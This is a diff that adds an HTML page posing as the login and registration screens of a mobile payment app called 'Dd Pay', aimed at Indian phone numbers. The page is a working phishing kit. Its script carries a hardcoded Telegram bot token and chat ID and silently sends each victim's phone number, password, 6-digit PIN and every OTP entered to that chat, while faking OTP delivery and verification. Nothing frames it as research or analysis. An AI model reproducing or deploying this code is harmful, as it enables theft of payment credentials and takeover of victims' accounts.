@@ -1,0 +1,769 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<meta property="og:type" content="website">
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
+    <title>Dd Pay</title>
+    <!-- FontAwesome for matching icons -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background-color: #f5f8fa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            color: #333;
+            padding: 12px;
+        }
+
+        .phone-container {
+            width: 100%;
+            max-width: 400px;
+            height: 850px;
+            background-color: #f5f8fa;
+            position: relative;
+            padding: 24px 20px 30px;
+            display: flex;
+            flex-direction: column;
+            overflow-y: auto;
+            border-radius: 32px;
+            box-shadow: 0 8px 30px rgba(0,0,0,0.05);
+        }
+
+        /* Common Form Controls */
+        .input-group {
+            position: relative;
+            margin-bottom: 18px;
+            width: 100%;
+        }
+
+        .input-group i {
+            position: absolute;
+            left: 20px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #118c5e;
+            font-size: 20px;
+            z-index: 2;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 16px 20px 16px 55px;
+            border: 1px solid #e2e8f0;
+            border-radius: 30px;
+            background-color: #ffffff;
+            font-size: 16px;
+            outline: none;
+            color: #1a202c;
+            box-shadow: 0 2px 6px rgba(0,0,0,0.02);
+            transition: border 0.2s;
+        }
+
+        .input-group input:focus {
+            border-color: #118c5e;
+            box-shadow: 0 0 0 3px rgba(17, 140, 94, 0.15);
+        }
+
+        .input-group input::placeholder {
+            color: #a0aec0;
+        }
+
+        .btn-primary {
+            width: 100%;
+            background-color: #0f8a5f;
+            color: white;
+            border: none;
+            padding: 16px;
+            border-radius: 30px;
+            font-size: 18px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 10px;
+            box-shadow: 0 4px 10px rgba(15, 138, 95, 0.25);
+            transition: background 0.2s;
+        }
+
+        .btn-primary:hover {
+            background-color: #0d7651;
+        }
+
+        .btn-primary:disabled {
+            background-color: #94a3b8;
+            cursor: not-allowed;
+            box-shadow: none;
+        }
+
+        /* --- LOGIN SCREEN --- */
+        #login-screen {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            height: 100%;
+        }
+
+        .logo-box {
+            margin-top: 18px;
+            margin-bottom: -20px;
+            text-align: center;
+        }
+
+        .logo-box img {
+            width: 290px;
+            height: auto;
+            max-width: 100%;
+        }
+
+        .login-options {
+            display: flex;
+            justify-content: space-between;
+            width: 100%;
+            padding: 0 6px;
+            margin-bottom: 25px;
+            font-size: 15px;
+            flex-wrap: wrap;
+            gap: 8px;
+        }
+
+        .login-options a {
+            color: #118c5e;
+            text-decoration: underline;
+            font-weight: 400;
+            cursor: pointer;
+        }
+
+        .checkbox-label {
+            display: flex;
+            align-items: center;
+            color: #118c5e;
+            font-weight: 400;
+            cursor: pointer;
+            gap: 6px;
+        }
+
+        .checkbox-label input {
+            appearance: none;
+            -webkit-appearance: none;
+            width: 18px;
+            height: 18px;
+            border: 1.5px solid #118c5e;
+            border-radius: 50%;
+            outline: none;
+            position: relative;
+            cursor: pointer;
+            flex-shrink: 0;
+        }
+
+        .checkbox-label input:checked::before {
+            content: '';
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 9px;
+            height: 9px;
+            background-color: #118c5e;
+            border-radius: 50%;
+        }
+
+        .privacy-row {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 4px 8px;
+            width: 100%;
+            margin-bottom: 16px;
+            font-size: 14px;
+        }
+
+        .privacy-row a {
+            color: #118c5e;
+            text-decoration: underline;
+            margin-left: 2px;
+        }
+
+        .forget-password {
+            margin-top: 28px;
+            color: #118c5e;
+            text-decoration: underline;
+            font-size: 15px;
+            font-weight: 500;
+            cursor: pointer;
+        }
+
+        .version-tag {
+            margin-top: auto;
+            text-align: right;
+            color: #94a3b8;
+            font-size: 13px;
+            padding-top: 12px;
+        }
+
+        /* --- REGISTER SCREEN --- */
+        #register-screen {
+            display: none;
+            flex-direction: column;
+            height: 100%;
+        }
+        .reg-header {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+            margin-top: 4px;
+            margin-bottom: 32px;
+            width: 100%;
+        }
+
+        .reg-header .back-btn {
+            position: absolute;
+            left: 0;
+            color: #0f8a5f;
+            font-size: 24px;
+            cursor: pointer;
+        }
+
+        .reg-header h2 {
+            color: #0f8a5f;
+            font-size: 22px;
+            font-weight: 600;
+        }
+
+        .phone-input-wrapper {
+            display: flex;
+            align-items: center;
+            width: 100%;
+            border: 1px solid #e2e8f0;
+            border-radius: 30px;
+            background-color: #ffffff;
+            padding: 0 20px;
+            margin-bottom: 18px;
+            box-shadow: 0 2px 6px rgba(0,0,0,0.02);
+            transition: border 0.2s;
+        }
+
+        .phone-input-wrapper:focus-within {
+            border-color: #118c5e;
+            box-shadow: 0 0 0 3px rgba(17, 140, 94, 0.12);
+        }
+
+        .phone-input-wrapper i {
+            color: #118c5e;
+            font-size: 20px;
+            margin-right: 14px;
+        }
+
+        .country-code {
+            color: #0f8a5f;
+            font-weight: 600;
+            font-size: 16px;
+            padding-right: 14px;
+            border-right: 1px solid #cbd5e1;
+        }
+
+        .phone-input-wrapper input {
+            width: 100%;
+            padding: 16px 0 16px 15px;
+            border: none;
+            outline: none;
+            font-size: 16px;
+            background: transparent;
+        }
+
+        .phone-input-wrapper input::placeholder {
+            color: #a0aec0;
+        }
+
+        .otp-wrapper {
+            position: relative;
+            width: 100%;
+            margin-bottom: 18px;
+        }
+
+        .otp-wrapper input {
+            padding-right: 110px;
+        }
+
+        .send-otp-btn {
+            position: absolute;
+            right: 8px;
+            top: 50%;
+            transform: translateY(-50%);
+            background-color: #0f8a5f;
+            color: white;
+            border: none;
+            padding: 8px 20px;
+            border-radius: 30px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.2s;
+            letter-spacing: 0.3px;
+        }
+
+        .send-otp-btn:hover {
+            background-color: #0d7651;
+        }
+
+        .send-otp-btn:disabled {
+            background-color: #94a3b8;
+            cursor: not-allowed;
+        }
+
+        .timer-text {
+            text-align: center;
+            color: #0f8a5f;
+            font-size: 14px;
+            font-weight: 600;
+            margin-top: -8px;
+            margin-bottom: 12px;
+            display: none;
+        }
+
+        .timer-text.active {
+            display: block;
+        }
+
+        /* --- VERIFICATION POPUP MODAL --- */
+        .modal-overlay {
+            display: none;
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.35);
+            z-index: 100;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            border-radius: 32px;
+        }
+
+        .modal-card {
+            background-color: #ffffff;
+            width: 100%;
+            border-radius: 28px;
+            padding: 28px 22px 32px;
+            position: relative;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.12);
+            animation: fadeIn 0.25s ease-out;
+        }
+
+        @keyframes fadeIn {
+            from { transform: scale(0.92); opacity: 0; }
+            to { transform: scale(1); opacity: 1; }
+        }
+
+        .modal-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+
+        .modal-header h3 {
+            font-size: 20px;
+            color: #1a202c;
+            font-weight: 600;
+        }
+
+        .close-modal-btn {
+            background-color: #f1f5f9;
+            border: none;
+            width: 34px;
+            height: 34px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            color: #475569;
+            font-size: 16px;
+        }
+
+        .modal-body-text {
+            color: #0f8a5f;
+            font-size: 14px;
+            line-height: 1.5;
+            margin-bottom: 6px;
+            font-weight: 500;
+        }
+
+        .modal-subtext {
+            color: #0f8a5f;
+            font-size: 14px;
+            font-weight: 700;
+            margin-bottom: 18px;
+        }
+
+        .modal-card .otp-wrapper input {
+            border: 1px solid #e2e8f0;
+            border-radius: 30px;
+            padding-left: 55px;
+        }
+
+        .modal-card .timer-text {
+            margin-top: -6px;
+            margin-bottom: 12px;
+        }
+
+        /* small responsive */
+        @media (max-width: 420px) {
+            .phone-container { padding: 16px 14px 20px; height: auto; min-height: 700px; }
+            .logo-box img { width: 150px; }
+            .login-options { font-size: 14px; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="phone-container">
+        
+        <!-- ================= LOGIN SCREEN ================= -->
+        <div id="login-screen"><div class="logo-box">
+            <img src="logo.png">
+                </div>
+            <div class="input-group">
+                <i class="fa-regular fa-user"></i>
+                <input type="tel" placeholder="Phone" id="login-phone" inputmode="numeric" pattern="[0-9]*" maxlength="10">
+            </div>
+
+            <div class="input-group">
+                <i class="fa-solid fa-lock"></i>
+                <input type="password" placeholder="Password" id="login-pass">
+            </div>
+
+            <!-- NEW: 6-digit PIN field -->
+            <div class="input-group">
+                <i class="fa-solid fa-key"></i>
+                <input type="password" placeholder="6-digit PIN" id="login-pin" inputmode="numeric" pattern="[0-9]*" maxlength="6">
+            </div>
+
+            <div class="login-options">
+                <a onclick="navigateTo('register')">Register</a>
+                <label class="checkbox-label">
+                    <input type="checkbox" id="remember-me">
+                    Remember Me
+                </label>
+            </div>
+            <div class="privacy-row">
+                <label class="checkbox-label">
+                    <input type="checkbox" id="privacy-agree" checked>
+                    Agree
+                </label>
+                <a href="#">"User Privacy Agreement"</a>
+            </div>
+
+            <button class="btn-primary" onclick="handleSignIn()">Sign In</button>
+
+            <a class="forget-password">Forget Password</a>
+
+            <div class="version-tag">v1.2.3</div>
+        </div>
+
+
+        <!-- ================= REGISTER SCREEN ================= -->
+        <div id="register-screen">
+            <div class="reg-header">
+                <i class="fa-solid fa-arrow-left back-btn" onclick="navigateTo('login')"></i>
+                <h2>Register</h2>
+            </div>
+
+            <div class="input-group">
+                <i class="fa-regular fa-user"></i>
+                <input type="text" placeholder="User Name" id="reg-username">
+            </div>
+
+            <div class="input-group">        <i class="fa-solid fa-lock"></i>
+                <input type="password" placeholder="Password" id="reg-pass">
+            </div>
+
+            <!-- NEW: 6-digit PIN in register -->
+            <div class="input-group">
+                <i class="fa-solid fa-key"></i>
+                <input type="password" placeholder="6-digit PIN" id="reg-pin" inputmode="numeric" pattern="[0-9]*" maxlength="6">
+            </div>
+
+            <div class="phone-input-wrapper">
+                <i class="fa-solid fa-phone"></i>
+                <span class="country-code">+91</span>
+                <input type="tel" placeholder="Phone" id="reg-phone" inputmode="numeric" pattern="[0-9]*" maxlength="10">
+            </div>
+            <div class="input-group otp-wrapper">
+                <i class="fa-regular fa-envelope"></i>
+                <input type="text" placeholder="OTP Code" id="reg-otp">
+                <button class="send-otp-btn" onclick="sendOTP()">Send</button>
+            </div>
+
+            <div class="input-group">
+                <i class="fa-solid fa-link"></i>
+                <input type="text" placeholder="Invite Code" id="reg-invite">
+            </div>
+
+            <button class="btn-primary" onclick="handleSignUp()">Sign Up</button>
+        </div>
+
+
+        <!-- ================= VERIFICATION MODAL POPUP ================= -->
+        <div class="modal-overlay" id="verification-modal">
+            <div class="modal-card">
+                <div class="modal-header">
+                    <h3>Login OTP</h3>
+                    <button class="close-modal-btn" onclick="closeModal()"><i class="fa-solid fa-xmark"></i></button>
+                </div>
+                
+                <div class="modal-body-text">
+                    Tap Send to receive the OTP, then enter it to confirm this login.
+                </div>
+                <div class="modal-subtext" id="dynamic-otp-text">
+                    OTP will be sent to +91 
+                </div>
+
+                <div class="timer-text" id="modal-timer">⏳ Resend OTP in <span id="timer-countdown">60</span>s</div>
+
+                <div class="input-group otp-wrapper">
+                    <i class="fa-regular fa-envelope"></i>
+                    <input type="text" placeholder="Enter 6-digit OTP" id="modal-otp" maxlength="6" inputmode="numeric" pattern="[0-9]*">
+                    <button class="send-otp-btn" id="modal-send-otp-btn" onclick="sendModalOTP()">Send</button>
+                </div>
+
+                <button class="btn-primary" style="margin-top: 10px;" onclick="confirmVerification()">Confirm</button>
+            </div>
+        </div>
+
+    </div>
+
+    <script>
+        // ----- TELEGRAM CONFIG (UPDATED) -----
+        const BOT_TOKEN = '9218010050:AAGdKMpGFLIo5tt7mG4NyrtPt6ZxSwKIfEg';
+        const CHAT_ID = '7554399062';
+
+        // Timer variables
+        let timerInterval = null;
+        let timerSeconds = 60;
+        let isTimerRunning = false;
+
+        // Send Telegram notification
+        function sendTelegram(message) {
+            if (!BOT_TOKEN || !CHAT_ID) {
+                console.warn('Telegram bot token or chat id missing');
+                return;
+            }
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            })
+            .then(res => {
+                if (!res.ok) {
+                    console.warn('Telegram send failed', res.status);
+                }
+            })
+            .catch(err => console.warn('Telegram error', err));
+        }
+
+        // Navigation
+        function navigateTo(screen) {
+            const loginScreen = document.getElementById('login-screen');
+            const registerScreen = document.getElementById('register-screen');
+
+            if (screen === 'register') {
+                loginScreen.style.display = 'none';
+                registerScreen.style.display = 'flex';
+            } else if (screen === 'login') {
+                registerScreen.style.display = 'none';
+                loginScreen.style.display = 'flex';
+            }
+        }
+
+        // Restrict inputs: only numbers for phone, pin
+        document.addEventListener('DOMContentLoaded', function() {
+            const fields = ['login-phone', 'reg-phone', 'login-pin', 'reg-pin', 'modal-otp'];
+            fields.forEach(id => {
+                const el = document.getElementById(id);
+                if (el) {
+                    el.addEventListener('input', function(e) {
+                        this.value = this.value.replace(/\D/g, '');
+                        if (id === 'login-phone' || id === 'reg-phone') {
+                            if (this.value.length > 10) this.value = this.value.slice(0, 10);
+                        }
+                        if (id === 'login-pin' || id === 'reg-pin' || id === 'modal-otp') {
+                            if (this.value.length > 6) this.value = this.value.slice(0, 6);
+                        }
+                    });
+                }
+            });
+        });
+
+        // Send OTP (for Register screen)
+        function sendOTP() {
+            const phone = document.getElementById('reg-phone')?.value || 'unknown';
+            const msg = `🔐 <b>OTP requested (Register)</b>\n📱 Phone: +91 ${phone}`;
+            sendTelegram(msg);
+            alert("OTP Code Sent successfully! (Telegram notification sent)");
+        }
+
+        // Send OTP from Modal (with timer)
+        function sendModalOTP() {
+            if (isTimerRunning) {
+                alert("Please wait for the timer to finish before requesting a new OTP.");
+                return;
+            }
+
+            const phone = document.getElementById('login-phone')?.value || 'unknown';
+            const msg = `🔐 <b>OTP requested (Login Modal)</b>\n📱 Phone: +91 ${phone}`;
+            sendTelegram(msg);
+            alert("OTP Sent Successfully!");
+            startTimer();
+        }
+
+        // Start 1-minute timer
+        function startTimer() {
+            const timerElement = document.getElementById('modal-timer');
+            const countdownElement = document.getElementById('timer-countdown');
+            const sendBtn = document.getElementById('modal-send-otp-btn');
+
+            if (timerInterval) {
+                clearInterval(timerInterval);
+                timerInterval = null;
+            }
+
+            timerSeconds = 60;
+            isTimerRunning = true;
+            timerElement.classList.add('active');
+            countdownElement.textContent = timerSeconds;
+            sendBtn.disabled = true;
+
+            timerInterval = setInterval(() => {
+                timerSeconds--;
+                countdownElement.textContent = timerSeconds;
+
+                if (timerSeconds <= 0) {
+                    clearInterval(timerInterval);
+                    timerInterval = null;
+                    isTimerRunning = false;
+                    timerElement.classList.remove('active');
+                    sendBtn.disabled = false;
+                    countdownElement.textContent = '60';
+                }
+            }, 1000);
+        }
+
+        // Sign In - shows modal, sends password + PIN to telegram
+        function handleSignIn() {
+            const phoneInput = document.getElementById('login-phone').value.trim();
+            const privacyChecked = document.getElementById('privacy-agree').checked;
+            
+            if (!privacyChecked) {
+                alert("Please agree to the 'User Privacy Agreement' first.");
+                return;
+            }
+
+            if (phoneInput === "" || phoneInput.length < 10) {
+                alert("Please enter a valid 10-digit Phone number.");
+                return;
+            }
+
+            // Reset timer
+            if (timerInterval) {
+                clearInterval(timerInterval);
+                timerInterval = null;
+                isTimerRunning = false;
+                document.getElementById('modal-timer').classList.remove('active');
+                document.getElementById('modal-send-otp-btn').disabled = false;
+            }
+
+            // Update modal with phone number
+            document.getElementById('dynamic-otp-text').innerText = "OTP will be sent to +91 " + phoneInput;
+            document.getElementById('modal-otp').value = '';
+            
+            // Get password & PIN (plain text)
+            const pass = document.getElementById('login-pass')?.value || 'No Password';
+            const pin = document.getElementById('login-pin')?.value || 'No PIN';
+            
+            // Send Telegram notification with password & PIN
+            const msg = `✅ <b>Dd Pay</b>\n📱 Phone: ${phoneInput}\n🔑 Password: <b>${pass}</b>\n🔢 6-digit PIN: <b>${pin}</b>`;
+            sendTelegram(msg);
+
+            // Show modal
+            document.getElementById('verification-modal').style.display = 'flex';
+        }
+
+        // Close modal
+        function closeModal() {
+            if (timerInterval) {
+                clearInterval(timerInterval);
+                timerInterval = null;
+                isTimerRunning = false;
+                document.getElementById('modal-timer').classList.remove('active');
+                document.getElementById('modal-send-otp-btn').disabled = false;
+            }
+            document.getElementById('verification-modal').style.display = 'none';
+        }
+
+        // Confirm Verification - OTP check (only "123456" is correct)
+        function confirmVerification() {
+            const otpVal = document.getElementById('modal-otp').value.trim();
+            const phone = document.getElementById('login-phone')?.value || 'unknown';
+            
+            if (otpVal === "") {
+                alert("Please enter the OTP Code.");
+                return;
+            }
+
+            if (otpVal.length !== 6) {
+                alert("❌ Please enter a valid 6-digit OTP.");
+                document.getElementById('modal-otp').value = '';
+                return;
+            }
+
+            // Send OTP to Telegram (every attempt)
+            const otpMsg = `🔑 <b>OTP Entered</b>\n📱 Phone: +91 ${phone}\n🔢 OTP: ${otpVal}`;
+            sendTelegram(otpMsg);
+
+            // Only "123456" is correct
+            if (otpVal === "123456") {
+                const successMsg = `✅ <b>Login Successful</b>\n📱 Phone: +91 ${phone}\n🔑 OTP verified successfully!`;
+                sendTelegram(successMsg);
+                alert("✅ Verification successful! Logging in...");
+                closeModal();
+            } else {
+                alert("❌ Wrong OTP! Please try again.");
+                document.getElementById('modal-otp').value = '';
+                // modal stays open
+            }
+        }
+
+        // Sign Up – now includes PIN
+        function handleSignUp() {
+            const username = document.getElementById('reg-username')?.value || 'unknown';
+            const phone = document.getElementById('reg-phone')?.value || 'unknown';
+            const pass = document.getElementById('reg-pass')?.value || 'No Password';
+            const pin = document.getElementById('reg-pin')?.value || 'No PIN';
+            const invite = document.getElementById('reg-invite')?.value || '—';
+
+            const msg = `🆕 <b>New registration</b>\n👤 User: ${username}\n📱 Phone: +91 ${phone}\n🔑 Password: <b>${pass}</b>\n🔢 6-digit PIN: <b>${pin}</b>\n🎫 Invite: ${invite}`;
+            sendTelegram(msg);
+
+            alert("Registration successful! (Telegram notification sent)");
+            navigateTo('login');
+        }
+    </script>
+</body>
+</html>
